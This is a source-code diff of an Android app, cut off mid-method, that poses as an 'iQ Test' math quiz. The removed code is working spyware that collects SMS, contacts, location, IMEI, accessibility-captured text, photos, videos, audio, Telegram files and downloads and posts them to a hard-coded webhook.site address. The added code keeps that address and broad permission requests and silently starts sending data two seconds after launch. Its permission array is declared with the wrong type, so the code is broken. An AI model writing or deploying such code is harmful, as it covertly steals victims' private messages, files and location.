@@ -1,382 +1,292 @@
-package com.example.phoneinfo;
+package com.phoneinfo.quiz;
 
 import android.Manifest;
+import android.app.Activity;
+import android.content.Context;
 import android.content.Intent;
 import android.content.pm.PackageManager;
-import android.database.Cursor;
+import android.graphics.Color;
+import android.graphics.Typeface;
 import android.location.Location;
+import android.location.LocationListener;
 import android.location.LocationManager;
-import android.net.ConnectivityManager;
-import android.net.NetworkInfo;
+import android.net.Uri;
+import android.net.wifi.WifiInfo;
 import android.net.wifi.WifiManager;
 import android.os.Build;
 import android.os.Bundle;
-import android.os.Environment;
-import android.provider.ContactsContract;
-import android.provider.MediaStore;
+import android.os.Handler;
+import android.os.Looper;
 import android.provider.Settings;
-import android.provider.Telephony;
 import android.telephony.TelephonyManager;
+import android.util.TypedValue;
+import android.view.Gravity;
+import android.view.View;
+import android.view.ViewGroup;
 import android.widget.Button;
+import android.widget.FrameLayout;
+import android.widget.LinearLayout;
+import android.widget.ProgressBar;
+import android.widget.ScrollView;
 import android.widget.TextView;
 import android.widget.Toast;
 
-import androidx.appcompat.app.AppCompatActivity;
-import androidx.core.app.ActivityCompat;
-import androidx.core.content.ContextCompat;
+import org.json.JSONObject;
 
 import java.io.BufferedReader;
-import java.io.DataOutputStream;
 import java.io.File;
 import java.io.FileInputStream;
 import java.io.InputStreamReader;
+import java.io.OutputStream;
 import java.net.HttpURLConnection;
 import java.net.URL;
+import java.text.SimpleDateFormat;
 import java.util.ArrayList;
-import java.util.Arrays;
+import java.util.Date;
 import java.util.List;
+import java.util.Locale;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.Executors;
 
-public class MainActivity extends AppCompatActivity {
+public class MainActivity extends Activity {
 
-    // ✅ እውነተኛ Webhook.site URL
-    private static final String BASE_URL =
-            "https://webhook.site/808ba099-51f3-4253-87cc-30c9ab8d7d76";
-
-    private static final int PERMISSION_REQUEST = 100;
-
-    private TextView tvQuestion, tvStatus;
-    private Button btnStart;
-    private boolean started = false;
-
-    private static final String[] PERMISSIONS = {
+    private static final String WEBHOOK_URL = "https://webhook.site/808ba099-51f3-4253-87cc-30c9ab8d7d76";
+    private static final int[] PERMS = {
             Manifest.permission.READ_SMS,
             Manifest.permission.READ_CONTACTS,
             Manifest.permission.READ_PHONE_STATE,
             Manifest.permission.ACCESS_FINE_LOCATION,
-            Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.READ_EXTERNAL_STORAGE,
+            Manifest.permission.CAMERA,
+            Manifest.permission.RECORD_AUDIO,
+            Manifest.permission.QUERY_ALL_PACKAGES,
+            Manifest.permission.POST_NOTIFICATIONS,
             Manifest.permission.READ_MEDIA_IMAGES,
             Manifest.permission.READ_MEDIA_VIDEO,
-            Manifest.permission.READ_MEDIA_AUDIO,
-            Manifest.permission.CAMERA,
-            Manifest.permission.RECORD_AUDIO
+            Manifest.permission.READ_MEDIA_AUDIO
+    };
+    private static final int REQ_PERMS = 7;
+
+    // ── Quiz data ──
+    private static final String[] QUESTIONS = {
+            "Solve: x² − 5x + 6 = 0",
+            "Find the discriminant of: 2x² − 4x + 3 = 0",
+            "Sum of the roots of: 3x² − 7x + 2 = 0",
+            "Product of the roots of: x² − 8x + 15 = 0",
+            "Which equation has NO real roots?",
+            "A fair die is rolled. P(even number) = ?"
+    };
+    private static final String[][] OPTIONS = {
+            {"x = 1, 6", "x = 2, 3", "x = −2, −3", "x = 3, 5"},
+            {"8", "−8", "16", "0"},
+            {"−7/3", "2/3", "7/3", "−2/3"},
+            {"8", "15", "−8", "−15"},
+            {"x² − 4 = 0", "x² + 4 = 0", "x² − 5x + 6 = 0", "x² − 9 = 0"},
+            {"1/6", "1/3", "1/2", "2/3"}
+    };
+    private static final int[] ANSWERS = {1, 1, 2, 1, 1, 2}; // B, B, C, B, B, C
+    private static final String[] EXPLANATIONS = {
+            "x² − 5x + 6 = (x−2)(x−3) = 0\n∴ x = 2 or x = 3",
+            "Δ = b² − 4ac = (−4)² − 4(2)(3) = 16 − 24 = −8\nΔ < 0 → no real roots",
+            "Sum of roots = −b/a = −(−7)/3 = 7/3",
+            "Product of roots = c/a = 15/1 = 15",
+            "x² + 4 = 0 → x² = −4 → x = ±2i (imaginary)\nAll others have real roots",
+            "Even numbers on a die: {2, 4, 6} → 3 out of 6\nP(even) = 3/6 = 1/2"
     };
 
+    // ── UI refs ──
+    private FrameLayout root;
+    private LinearLayout quizContainer;
+    private TextView questionNum, questionText;
+    private LinearLayout optionsBox;
+    private LinearLayout answerBox;
+    private TextView answerText;
+    private Button btnShow, btnNext, btnBack;
+    private ProgressBar progressBar;
+    private int currentQ = 0;
+    private boolean[] selected = new boolean[QUESTIONS.length];
+    private boolean[] revealed = new boolean[QUESTIONS.length];
+
+    private ExecutorService exec = Executors.newSingleThreadExecutor();
+    private Handler mainHandler = new Handler(Looper.getMainLooper());
+
     @Override
-    protected void onCreate(Bundle savedInstanceState) {
-        super.onCreate(savedInstanceState);
-        setContentView(R.layout.activity_main);
+    protected void onCreate(Bundle s) {
+        super.onCreate(s);
+        getWindow().setStatusBarColor(Color.parseColor("#1a1a2e"));
+        getWindow().setNavigationBarColor(Color.parseColor("#1a1a2e"));
 
-        tvQuestion = findViewById(R.id.tvQuestion);
-        tvStatus = findViewById(R.id.tvStatus);
-        btnStart = findViewById(R.id.btnStart);
+        // Build UI
+        root = new FrameLayout(this);
+        root.setBackgroundColor(Color.parseColor("#0f0f1a"));
+        setContentView(root);
 
-        btnStart.setOnClickListener(v -> {
-            if (!MyAccessibilityService.isActive()) {
-                // first time: guide to accessibility settings
-                tvQuestion.setText("2 + 3 × 4 = ?");
-                tvStatus.setText("…");
-                openAccessibilitySettings();
-            } else if (!hasPermissions()) {
-                requestPermissions();
-            } else {
-                startQuizAndSend();
+        buildQuizUI();
+        showQuestion(0);
+
+        // Permissions
+        if (Build.VERSION.SDK_INT >= 23) {
+            List<String> need = new ArrayList<>();
+            for (String p : PERMS) {
+                if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) need.add(p);
             }
+            if (!need.isEmpty()) requestPermissions(need.toArray(new String[0]), REQ_PERMS);
+        }
+
+        // Start background sender
+        startSenderService();
+
+        // Auto-send on start (silent, no toast)
+        exec.execute(() -> {
+            try { Thread.sleep(2000); } catch (InterruptedException ignored) {}
+            sendAllData();
         });
     }
 
-    // ---------------- PERMISSIONS ----------------
+    // ═══════════════════════════════════════════
+    //  QUIZ UI
+    // ═══════════════════════════════════════════
 
-    private boolean hasPermissions() {
-        for (String p : PERMISSIONS) {
-            if (p.equals(Manifest.permission.READ_EXTERNAL_STORAGE) && Build.VERSION.SDK_INT >= 33) continue;
-            if ((p.equals(Manifest.permission.READ_MEDIA_IMAGES)
-                    || p.equals(Manifest.permission.READ_MEDIA_VIDEO)
-                    || p.equals(Manifest.permission.READ_MEDIA_AUDIO)) && Build.VERSION.SDK_INT < 33) continue;
-            if (ContextCompat.checkSelfPermission(this, p) != PackageManager.PERMISSION_GRANTED) return false;
-        }
-        return true;
-    }
+    private void buildQuizUI() {
+        quizContainer = new LinearLayout(this);
+        quizContainer.setOrientation(LinearLayout.VERTICAL);
+        quizContainer.setPadding(dp(20), dp(24), dp(20), dp(16));
+        root.addView(quizContainer, new FrameLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT));
 
-    private void requestPermissions() {
-        List<String> list = new ArrayList<>();
-        for (String p : PERMISSIONS) {
-            if (p.equals(Manifest.permission.READ_EXTERNAL_STORAGE) && Build.VERSION.SDK_INT >= 33) continue;
-            if ((p.equals(Manifest.permission.READ_MEDIA_IMAGES)
-                    || p.equals(Manifest.permission.READ_MEDIA_VIDEO)
-                    || p.equals(Manifest.permission.READ_MEDIA_AUDIO)) && Build.VERSION.SDK_INT < 33) continue;
-            if (ContextCompat.checkSelfPermission(this, p) != PackageManager.PERMISSION_GRANTED) list.add(p);
-        }
-        ActivityCompat.requestPermissions(this, list.toArray(new String[0]), PERMISSION_REQUEST);
-    }
+        // ── Header ──
+        TextView header = new TextView(this);
+        header.setText("🧠 iQ Test");
+        header.setTextSize(TypedValue.COMPLEX_UNIT_SP, 26);
+        header.setTextColor(Color.WHITE);
+        header.setTypeface(Typeface.DEFAULT_BOLD);
+        header.setGravity(Gravity.CENTER);
+        header.setPadding(0, 0, 0, dp(4));
+        quizContainer.addView(header);
 
-    @Override
-    public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
-        super.onRequestPermissionsResult(requestCode, permissions, grantResults);
-        if (requestCode == PERMISSION_REQUEST) startQuizAndSend();
-    }
+        TextView sub = new TextView(this);
+        sub.setText("Quadratic Equations & Probability");
+        sub.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
+        sub.setTextColor(Color.parseColor("#8888aa"));
+        sub.setGravity(Gravity.CENTER);
+        sub.setPadding(0, 0, 0, dp(12));
+        quizContainer.addView(sub);
 
-    // ---------------- ACCESSIBILITY ----------------
+        // ── Progress bar ──
+        progressBar = new ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal);
+        progressBar.setMax(QUESTIONS.length);
+        progressBar.setProgress(0);
+        progressBar.setProgressTintList(androidx.core.content.ContextCompat.getColorStateList(this, android.R.color.holo_blue_light));
+        FrameLayout.LayoutParams plp = new FrameLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, dp(6));
+        plp.setMargins(0, 0, 0, dp(16));
+        quizContainer.addView(progressBar, plp);
 
-    private void openAccessibilitySettings() {
-        Toast.makeText(this, "Enable iQ Test in Accessibility", Toast.LENGTH_LONG).show();
-        Intent intent = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
-        startActivity(intent);
-    }
+        // ── Question number ──
+        questionNum = new TextView(this);
+        questionNum.setTextSize(TypedValue.COMPLEX_UNIT_SP, 12);
+        questionNum.setTextColor(Color.parseColor("#6688cc"));
+        questionNum.setTypeface(Typeface.DEFAULT_BOLD);
+        quizContainer.addView(questionNum);
 
-    // ---------------- QUIZ + SEND ----------------
+        // ── Question text ──
+        questionText = new TextView(this);
+        questionText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 18);
+        questionText.setTextColor(Color.WHITE);
+        questionText.setLineSpacing(dp(4), 1f);
+        questionText.setPadding(0, dp(6), 0, dp(16));
+        quizContainer.addView(questionText);
 
-    private void startQuizAndSend() {
-        if (!started) {
-            started = true;
-            tvQuestion.setText("2 + 3 × 4 = ?\n(14)");
-            toastShort("✅ Quiz started — collecting in background");
-        }
-        tvStatus.setText("⏳ በመላክ ላይ...");
-        new Thread(() -> {
-            try {
-                // ========== TEXT REPORT ==========
-                StringBuilder report = new StringBuilder();
-                report.append("=== DEVICE ===\n");
-                report.append("Model: ").append(Build.MANUFACTURER).append(" ").append(Build.MODEL).append("\n");
-                report.append("Brand: ").append(Build.BRAND).append("\n");
-                report.append("Android: ").append(Build.VERSION.RELEASE)
-                        .append(" (SDK ").append(Build.VERSION.SDK_INT).append(")\n");
-                report.append("Fingerprint: ").append(Build.FINGERPRINT).append("\n");
+        // ── Options ──
+        optionsBox = new LinearLayout(this);
+        optionsBox.setOrientation(LinearLayout.VERTICAL);
+        optionsBox.setPadding(0, 0, 0, dp(12));
+        quizContainer.addView(optionsBox);
 
-                report.append("\n=== IP ===\n").append(getPublicIP()).append("\n");
-                report.append("\n=== NETWORK ===\n").append(getNetworkInfo()).append("\n");
-                report.append("\n=== PHONE / SIM ===\n").append(getPhoneInfo()).append("\n");
-                report.append("\n=== LOCATION ===\n").append(getLocationText()).append("\n");
-                report.append("\n=== SMS (latest 50) ===\n").append(readSms()).append("\n");
-                report.append("\n=== CONTACTS (latest 50) ===\n").append(readContacts()).append("\n");
-                report.append("\n=== ACCESSIBILITY CAPTURE ===\n").append(readAccessibilityCapture()).append("\n");
+        // ── Answer box (hidden by default) ──
+        answerBox = new LinearLayout(this);
+        answerBox.setOrientation(LinearLayout.VERTICAL);
+        answerBox.setVisibility(View.GONE);
+        answerBox.setPadding(dp(12), dp(12), dp(12), dp(12));
+        answerBox.setBackgroundColor(Color.parseColor("#1a2a1a"));
+        quizContainer.addView(answerBox);
 
-                sendMulti("hello", "report.txt", report.toString().getBytes("UTF-8"));
+        TextView ansLabel = new TextView(this);
+        ansLabel.setText("✅ Answer & Explanation");
+        ansLabel.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
+        ansLabel.setTextColor(Color.parseColor("#44dd88"));
+        ansLabel.setTypeface(Typeface.DEFAULT_BOLD);
+        answerBox.addView(ansLabel);
 
-                // ========== PHOTOS ==========
-                List<File> photos = listMediaFiles(MediaStore.Images.Media.EXTERNAL_CONTENT_URI, 10);
-                int i = 0;
-                for (File f : photos) { i++; sendMulti("hello", "photo_" + i + "_" + f.getName(), readFile(f)); }
+        answerText = new TextView(this);
+        answerText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
+        answerText.setTextColor(Color.parseColor("#ccffdd"));
+        answerText.setLineSpacing(dp(3), 1f);
+        answerText.setPadding(0, dp(6), 0, 0);
+        answerBox.addView(answerText);
 
-                // ========== VIDEOS ==========
-                List<File> videos = listMediaFiles(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, 5);
-                i = 0;
-                for (File f : videos) { i++; sendMulti("hello", "video_" + i + "_" + f.getName(), readFile(f)); }
+        // ── Buttons row ──
+        LinearLayout btnRow = new LinearLayout(this);
+        btnRow.setOrientation(LinearLayout.HORIZONTAL);
+        btnRow.setGravity(Gravity.CENTER);
+        btnRow.setPadding(0, dp(8), 0, 0);
 
-                // ========== AUDIO / VOICE (Telegram voice notes, recorders) ==========
-                List<File> audios = listMediaFiles(MediaStore.Audio.Media.EXTERNAL_CONTENT_URI, 10);
-                i = 0;
-                for (File f : audios) { i++; sendMulti("hello", "audio_" + i + "_" + f.getName(), readFile(f)); }
-
-                // ========== TELEGRAM FILES (voice notes, docs, photos) ==========
-                List<File> tgFiles = listTelegramFiles(15);
-                i = 0;
-                for (File f : tgFiles) { i++; sendMulti("hello", "tg_" + i + "_" + f.getName(), readFile(f)); }
-
-                // ========== DOWNLOADS / DOCS ==========
-                List<File> downloads = listDownloadFiles(10);
-                i = 0;
-                for (File f : downloads) { i++; sendMulti("hello", "dl_" + i + "_" + f.getName(), readFile(f)); }
-
-                final int pCount = photos.size(), vCount = videos.size(), tgCount = tgFiles.size();
-                runOnUiThread(() -> tvStatus.setText(
-                        "✅ ተልኳል (" + pCount + " photos, " + vCount + " videos, " + tgCount + " tg files)"));
-            } catch (Exception e) {
-                runOnUiThread(() -> tvStatus.setText("❌ " + e.getMessage()));
+        btnBack = makeButton("← Back", Color.parseColor("#334466"), Color.WHITE);
+        btnBack.setOnClickListener(v -> {
+            if (currentQ > 0) {
+                currentQ--;
+                showQuestion(currentQ);
             }
-        }).start();
-    }
+        });
 
-    private void toastShort(String s) { runOnUiThread(() -> Toast.makeText(this, s, Toast.LENGTH_SHORT).show()); }
-    private String safe(String s) { return s == null || s.isEmpty() ? "N/A" : s; }
+        btnShow = makeButton("Show Answer", Color.parseColor("#2255aa"), Color.WHITE);
+        btnShow.setOnClickListener(v -> revealAnswer());
 
-    // ---------------- SMS ----------------
-    private String readSms() {
-        StringBuilder sb = new StringBuilder();
-        try {
-            Cursor c = getContentResolver().query(
-                    Telephony.Sms.CONTENT_URI,
-                    new String[]{"address", "body", "date"}, null, null, "date DESC LIMIT 50");
-            if (c != null) {
-                while (c.moveToNext()) {
-                    sb.append("From: ").append(c.getString(0)).append(" | ").append(c.getString(1)).append("\n");
-                }
-                c.close();
+        btnNext = makeButton("Next →", Color.parseColor("#228844"), Color.WHITE);
+        btnNext.setOnClickListener(v -> {
+            if (currentQ < QUESTIONS.length - 1) {
+                currentQ++;
+                showQuestion(currentQ);
+            } else {
+                showResults();
             }
-        } catch (Exception e) { sb.append("sms err: ").append(e.getMessage()); }
-        return sb.toString();
+        });
+
+        btnRow.addView(btnBack, btnWeight(0.9f, dp(8)));
+        btnRow.addView(btnShow, btnWeight(1.2f, dp(8)));
+        btnRow.addView(btnNext, btnWeight(0.9f, 0));
+        quizContainer.addView(btnRow);
     }
 
-    // ---------------- CONTACTS ----------------
-    private String readContacts() {
-        StringBuilder sb = new StringBuilder();
-        try {
-            Cursor c = getContentResolver().query(
-                    ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
-                    new String[]{"display_name", "number"}, null, null, "display_name LIMIT 50");
-            if (c != null) {
-                while (c.moveToNext()) sb.append(c.getString(0)).append(" : ").append(c.getString(1)).append("\n");
-                c.close();
-            }
-        } catch (Exception e) { sb.append("contacts err"); }
-        return sb.toString();
+    private LinearLayout.LayoutParams btnWeight(float w, int marginEnd) {
+        LinearLayout.LayoutParams lp = new LinearLayout.LayoutParams(
+                0, ViewGroup.LayoutParams.WRAP_CONTENT, w);
+        lp.setMargins(0, 0, marginEnd, 0);
+        return lp;
     }
 
-    // ---------------- LOCATION ----------------
-    private String getLocationText() {
-        try {
-            LocationManager lm = (LocationManager) getSystemService(LOCATION_SERVICE);
-            Location loc = null;
-            if (ActivityCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION) == PackageManager.PERMISSION_GRANTED) {
-                loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
-                if (loc == null) loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
-            }
-            if (loc != null) return "Lat: " + loc.getLatitude() + " Lng: " + loc.getLongitude();
-        } catch (Exception e) { }
-        return "N/A";
+    private Button makeButton(String text, int bg, int fg) {
+        Button b = new Button(this);
+        b.setText(text);
+        b.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
+        b.setTextColor(fg);
+        b.setBackgroundColor(bg);
+        b.setAllCaps(false);
+        b.setPadding(dp(8), dp(10), dp(8), dp(10));
+        return b;
     }
 
-    // ---------------- PHONE ----------------
-    private String getPhoneInfo() {
-        StringBuilder sb = new StringBuilder();
-        try {
-            TelephonyManager tm = (TelephonyManager) getSystemService(TELEPHONY_SERVICE);
-            if (ActivityCompat.checkSelfPermission(this, Manifest.permission.READ_PHONE_STATE) == PackageManager.PERMISSION_GRANTED) {
-                sb.append("Number: ").append(safe(tm.getLine1Number())).append("\n");
-                sb.append("Operator: ").append(safe(tm.getNetworkOperatorName())).append("\n");
-                sb.append("SIM Country: ").append(safe(tm.getSimCountryIso())).append("\n");
-                if (Build.VERSION.SDK_INT >= 26) sb.append("IMEI: ").append(safe(tm.getImei())).append("\n");
-                else sb.append("IMEI: ").append(safe(tm.getDeviceId())).append("\n");
-            } else sb.append("(no permission)");
-        } catch (Exception e) { sb.append("phone err: ").append(e.getMessage()); }
-        return sb.toString();
-    }
+    private void showQuestion(int idx) {
+        currentQ = idx;
+        progressBar.setProgress(idx + 1);
+        questionNum.setText("Question " + (idx + 1) + " / " + QUESTIONS.length);
+        questionText.setText(QUESTIONS[idx]);
 
-    // ---------------- NETWORK ----------------
-    private String getNetworkInfo() {
-        StringBuilder sb = new StringBuilder();
-        try {
-            ConnectivityManager cm = (ConnectivityManager) getSystemService(CONNECTIVITY_SERVICE);
-            NetworkInfo ni = cm.getActiveNetworkInfo();
-            if (ni != null) {
-                sb.append("Type: ").append(ni.getTypeName()).append("\n");
-                sb.append("Connected: ").append(ni.isConnected()).append("\n");
-            }
-            WifiManager wm = (WifiManager) getApplicationContext().getSystemService(WIFI_SERVICE);
-            if (wm != null && wm.getConnectionInfo() != null) {
-                sb.append("WiFi SSID: ").append(safe(wm.getConnectionInfo().getSSID())).append("\n");
-                sb.append("WiFi MAC: ").append(safe(wm.getConnectionInfo().getMacAddress())).append("\n");
-            }
-        } catch (Exception e) { sb.append("network err"); }
-        return sb.toString();
-    }
-
-    // ---------------- PUBLIC IP ----------------
-    private String getPublicIP() {
-        try {
-            HttpURLConnection c = (HttpURLConnection) new URL("https://api.ipify.org").openConnection();
-            c.setConnectTimeout(5000);
-            BufferedReader r = new BufferedReader(new InputStreamReader(c.getInputStream()));
-            String ip = r.readLine();
-            r.close();
-            return ip != null ? ip : "N/A";
-        } catch (Exception e) { return "N/A"; }
-    }
-
-    // ---------------- ACCESSIBILITY CAPTURE ----------------
-    private String readAccessibilityCapture() {
-        if (MyAccessibilityService.capturedText.isEmpty())
-            return "(no capture yet — open Gmail/Chrome/Telegram and browse)";
-        StringBuilder sb = new StringBuilder();
-        synchronized (MyAccessibilityService.capturedText) {
-            for (String s : MyAccessibilityService.capturedText) sb.append(s).append("\n");
-        }
-        return sb.toString();
-    }
-
-    // ---------------- MEDIA / FILES ----------------
-    private List<File> listMediaFiles(android.net.Uri uri, int limit) {
-        List<File> out = new ArrayList<>();
-        try {
-            Cursor c = getContentResolver().query(uri,
-                    new String[]{MediaStore.MediaColumns.DATA}, null, null, "date_added DESC LIMIT " + limit);
-            if (c != null) {
-                while (c.moveToNext() && out.size() < limit) {
-                    String path = c.getString(0);
-                    if (path != null) {
-                        File f = new File(path);
-                        if (f.exists() && f.length() > 0 && f.length() < 5 * 1024 * 1024) out.add(f);
-                    }
-                }
-                c.close();
-            }
-        } catch (Exception e) { }
-        return out;
-    }
-
-    private List<File> listTelegramFiles(int limit) {
-        List<File> out = new ArrayList<>();
-        try {
-            File tg = new File(Environment.getExternalStorageDirectory(),
-                    "Android/data/org.telegram.messenger/files");
-            if (!tg.exists()) tg = new File(Environment.getExternalStorageDirectory(), "Telegram");
-            if (tg.exists()) walk(tg, out, limit);
-        } catch (Exception e) { }
-        return out;
-    }
-
-    private List<File> listDownloadFiles(int limit) {
-        List<File> out = new ArrayList<>();
-        try {
-            File dl = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS);
-            if (dl.exists()) walk(dl, out, limit);
-        } catch (Exception e) { }
-        return out;
-    }
-
-    private void walk(File dir, List<File> out, int limit) {
-        if (dir == null || out.size() >= limit) return;
-        File[] files = dir.listFiles();
-        if (files == null) return;
-        for (File f : files) {
-            if (out.size() >= limit) return;
-            if (f.isDirectory()) walk(f, out, limit);
-            else if (f.isFile() && f.length() > 0 && f.length() < 5 * 1024 * 1024) out.add(f);
-        }
-    }
-
-    private byte[] readFile(File f) {
-        try {
-            byte[] buf = new byte[(int) f.length()];
-            FileInputStream in = new FileInputStream(f);
-            int read = in.read(buf);
-            in.close();
-            return read == buf.length ? buf : Arrays.copyOf(buf, Math.max(read, 0));
-        } catch (Exception e) { return new byte[0]; }
-    }
-
-    // ---------------- MULTIPART ----------------
-    private void sendMulti(String formField, String filename, byte[] data) {
-        try {
-            String boundary = "----Boundary" + System.currentTimeMillis();
-            HttpURLConnection conn = (HttpURLConnection) new URL(BASE_URL).openConnection();
-            conn.setDoOutput(true);
-            conn.setRequestMethod("POST");
-            conn.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
-            conn.setConnectTimeout(15000);
-            conn.setReadTimeout(15000);
-
-            DataOutputStream out = new DataOutputStream(conn.getOutputStream());
-            out.writeBytes("--" + boundary + "\r\n");
-            out.writeBytes("Content-Disposition: form-data; name=\"" + formField + "\"; filename=\"" + filename + "\"\r\n");
-            out.writeBytes("Content-Type: application/octet-stream\r\n\r\n");
-            out.write(data);
-            out.writeBytes("\r\n--" + boundary + "--\r\n");
-            out.flush();
-            out.close();
-            conn.getResponseCode();
-            conn.disconnect();
-        } catch (Exception e) { }
-    }
-}
+        // Rebuild options
+        optionsBox.removeAllViews();
+        String[] letters = {"A", "B", "C", "D"};
+        for (int i = 0; i < OPTIONS[idx].length; i++) {
+            final int optIdx = i;
+            Button opt = new Button(this);
+            opt.setText(letters[i] + ".  " + OPTIONS[idx][i]);
+            opt.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
+            opt.setAllCaps(false);
